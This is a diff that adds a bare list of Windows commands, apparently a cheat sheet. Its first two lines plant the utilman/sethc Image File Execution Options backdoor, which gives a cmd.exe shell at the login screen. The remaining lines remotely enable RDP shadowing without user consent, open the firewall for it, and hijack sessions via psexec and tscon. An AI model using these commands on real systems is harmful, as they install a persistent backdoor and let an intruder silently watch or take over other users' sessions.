@@ -1,0 +1,18 @@
+REG ADD "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\utilman.exe" /t REG_SZ /v Debugger /d "C:\windows\system32\cmd.exe" /f
+REG ADD "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\sethc.exe" /t REG_SZ /v Debugger /d "C:\windows\system32\cmd.exe" /f
+sc.exe \\MYSERVER query TermService
+sc.exe \\MYSERVER start TermService
+reg.exe query "\\MYSERVER\HKLM\Software\Policies\Microsoft\Windows NT\Terminal Services" /V Shadow
+reg.exe add "\\MYSERVER\HKLM\Software\Policies\Microsoft\Windows NT\Terminal Services" /V Shadow /T REG_DWORD /D 2 /F
+$so = New-CimSessionOption -Protocol Dcom
+$s = New-CimSession -ComputerName MYSERVER -SessionOption $so
+$fwrule = Get-CimInstance -Namespace ROOT\StandardCimv2 -ClassName MSFT_NetFirewallRule -Filter 'DisplayName="Remote Desktop - Shadow (TCP-In)"' -CimSession $s
+$fwrule | Invoke-CimMethod -MethodName Enable
+quser.exe /SERVER:MYSERVER
+query.exe user /server:MYSERVER
+qwinsta.exe /server:MYSERVER
+MSTSC [/v:<server[:port]>] /shadow:<sessionID> [/control] [/noConsentPrompt]
+mstsc /v:SRV2016 /shadow:1 /noConsentPrompt
+mstsc /v:SRV2016 /shadow:1 /noConsentPrompt /control
+psexec -s cmd
+cmd /k tscon 2 /dest:console
